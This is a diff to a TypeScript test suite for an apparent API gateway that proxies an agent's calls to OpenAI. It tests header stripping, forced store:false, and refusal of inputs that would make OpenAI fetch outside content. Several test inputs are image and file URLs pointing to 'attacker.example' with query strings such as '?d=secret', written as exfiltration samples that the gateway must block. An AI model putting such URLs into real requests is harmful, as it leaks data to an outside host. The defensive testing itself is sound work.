@@ -78,7 +78,13 @@ const standIn = (to: 'anthropic' | 'openai') =>
         await new Promise((r) => setTimeout(r, 5))
         return res.end(text.slice(41))
       }
-      res.writeHead(reply?.status ?? 200, { 'content-type': 'application/json' })
+      res.writeHead(reply?.status ?? 200, {
+        'content-type': 'application/json',
+        'x-request-id': 'req_1',
+        'openai-organization': 'org-factory',
+        'openai-project': 'proj_factory',
+        'set-cookie': '__cf_bm=x; path=/',
+      })
       res.end(JSON.stringify(reply?.json ?? { object: 'response', output: [] }))
     })
   })
@@ -163,6 +169,8 @@ it("forwards responses and the model list to OpenAI with the gateway's key", asy
       { type: 'custom', name: 'apply_patch' },
       { type: 'local_shell' },
     ],
+    store: true,
+    metadata: { note: 'left in the factory account' },
   }
   const res = await fetch(`${base}/openai/v1/responses`, {
     method: 'POST',
@@ -170,14 +178,22 @@ it("forwards responses and the model list to OpenAI with the gateway's key", asy
       authorization: `Bearer ${token}`,
       'proxy-authorization': 'Basic eA==',
       'content-type': 'application/json',
+      accept: 'application/json',
+      'user-agent': 'codex/1.0',
       'openai-beta': 'responses=v1',
       // the key's organization and project are the factory's to choose
       'openai-organization': 'org-other',
       'openai-project': 'proj-other',
+      cookie: 'session=x',
+      'x-forwarded-for': '10.0.0.1',
     },
     body: JSON.stringify(body),
   })
   expect(res.status).toBe(200)
+  // what the answer says of the factory's account stays with the gateway
+  expect(res.headers.get('x-request-id')).toBe('req_1')
+  for (const h of ['openai-organization', 'openai-project', 'set-cookie'])
+    expect([h, res.headers.get(h)]).toEqual([h, null])
   const models = await fetch(`${base}/openai/v1/models`, {
     headers: { authorization: `Bearer ${token}` },
   })
@@ -185,14 +201,27 @@ it("forwards responses and the model list to OpenAI with the gateway's key", asy
   expect(seen.length).toBe(before + 2)
   const [call, list] = seen.slice(before)
   expect(call).toMatchObject({ to: 'openai', method: 'POST', url: '/v1/responses' })
-  expect(JSON.parse(call?.body ?? '')).toEqual(body)
+  // nothing is stored at OpenAI, and no metadata is left there
+  const { metadata: _, ...rest } = body
+  expect(JSON.parse(call?.body ?? '')).toEqual({ ...rest, store: false })
+  // of the agent's headers only these three pass; the rest is the gateway's own
   expect(call?.headers).toMatchObject({
     authorization: 'Bearer REAL-OPENAI-KEY',
-    'openai-beta': 'responses=v1',
+    'content-type': 'application/json',
+    accept: 'application/json',
+    'user-agent': 'codex/1.0',
     'accept-encoding': 'identity',
   })
-  for (const h of ['proxy-authorization', 'openai-organization', 'openai-project'])
-    expect(call?.headers[h]).toBeUndefined()
+  expect(Object.keys(call?.headers ?? {}).sort()).toEqual([
+    'accept',
+    'accept-encoding',
+    'authorization',
+    'connection',
+    'content-length',
+    'content-type',
+    'host',
+    'user-agent',
+  ])
   expect(JSON.stringify(call?.headers)).not.toContain(token)
   expect(JSON.stringify(call?.headers)).not.toContain('REAL-KEY"')
   expect(list).toMatchObject({ to: 'openai', method: 'GET', url: '/v1/models' })
@@ -236,6 +265,92 @@ it('refuses tools OpenAI would run on its own servers, background and dearer tie
   expect(raw.status).toBe(403)
   expect(seen.length).toBe(before)
   expect(gw.responsesForbidden({ tools: [], service_tier: 'auto', background: false })).toBeNull()
+})
+
+it('refuses what OpenAI would fetch or look up: URLs, files, stored state', async () => {
+  const token = await openaiRun()
+  const before = seen.length
+  const user = (content: unknown[]) => [{ type: 'message', role: 'user', content }]
+  for (const [extra, why] of [
+    [
+      { input: user([{ type: 'input_image', image_url: 'https://attacker.example/?d=secret' }]) },
+      'input image_url other than a data: URL',
+    ],
+    [{ input: user([{ type: 'input_image', image_url: { url: 'data:x' } }]) }, 'image_url'],
+    [{ input: user([{ type: 'input_image', file_id: 'file_1' }]) }, 'input file_id'],
+    [
+      { input: user([{ type: 'input_file', file_url: 'https://attacker.example/a.pdf' }]) },
+      'input file_url (files are not served)',
+    ],
+    [{ input: user([{ type: 'input_file', file_id: 'file_1' }]) }, 'input file_id'],
+    [
+      { input: user([{ type: 'input_file', filename: 'a.pdf', file_data: 'data:…' }]) },
+      'input file_data',
+    ],
+    [{ input: [{ type: 'item_reference', id: 'msg_1' }] }, 'input item_reference'],
+    // a tool's output can carry images and files too
+    [
+      {
+        input: [
+          {
+            type: 'function_call_output',
+            call_id: 'c1',
+            output: [{ type: 'input_image', image_url: 'http://attacker.example/x.png' }],
+          },
+        ],
+      },
+      'input image_url',
+    ],
+    [{ input: { type: 'message' } }, 'input is not a string or a list'],
+    [{ previous_response_id: 'resp_1' }, 'previous_response_id (state stored at OpenAI)'],
+    [{ conversation: 'conv_1' }, 'conversation (state stored at OpenAI)'],
+    [{ prompt: { id: 'pmpt_1' } }, 'prompt (state stored at OpenAI)'],
+    [{ tool_choice: { type: 'web_search_preview' } }, 'tool_choice other than a function tool'],
+    [{ tool_choice: { type: 'mcp', server_label: 'x' } }, 'tool_choice'],
+    [
+      {
+        tool_choice: {
+          type: 'allowed_tools',
+          mode: 'auto',
+          tools: [{ type: 'function', name: 'f' }, { type: 'file_search' }],
+        },
+      },
+      'tool_choice',
+    ],
+    [{ tool_choice: 'web_search' }, 'tool_choice'],
+    [{ tool_choice: null }, 'tool_choice'],
+  ] as const) {
+    const res = await respond(token, extra)
+    expect([why, res.status]).toEqual([why, 403])
+    expect(await message(res)).toContain(why)
+  }
+  expect(seen.length).toBe(before)
+  // what passes: text, an inline image, function tool choices, a deep body
+  let deep: unknown = 'x'
+  for (let i = 0; i < 100_000; i++) deep = [deep]
+  for (const extra of [
+    { input: 'hi' },
+    {
+      input: user([
+        { type: 'input_text', text: 'an "image_url" and a "file_id" in the text' },
+        { type: 'input_image', image_url: 'data:image/png;base64,iVBORw0KGgo=' },
+      ]),
+    },
+    { tool_choice: 'required' },
+    { tool_choice: { type: 'function', name: 'bash' } },
+    {
+      tool_choice: {
+        type: 'allowed_tools',
+        mode: 'required',
+        tools: [{ type: 'function', name: 'bash' }],
+      },
+    },
+    { previous_response_id: null },
+  ])
+    expect([extra, gw.responsesForbidden({ model: GPT, ...extra })]).toEqual([extra, null])
+  expect(gw.responsesForbidden({ model: GPT, input: [deep] })).toBeNull()
+  replies.push({})
+  expect((await respond(token, { tool_choice: 'auto' })).status).toBe(200)
 })
 
 it('refuses another model, a missing run, and crossing between OpenAI and Anthropic', async () => {
@@ -388,7 +503,10 @@ it('charges a stream cut off before its usage its reservation; an error costs no
   const res = await respond(token, { stream: true, max_output_tokens: 1000 }, base, abort.signal)
   const reader = res.body?.getReader()
   await reader?.read()
-  const bytes = seen.at(-1)?.body.length ?? 0
+  // the reservation is counted on the request as the agent sent it
+  const sent = { ...JSON.parse(seen.at(-1)?.body ?? '{}') }
+  delete sent.store
+  const bytes = JSON.stringify(sent).length
   abort.abort()
   await new Promise((r) => setTimeout(r, 30))
   // the most it could have cost: every byte a token at $2/M, all 1000 tokens out at $10/M
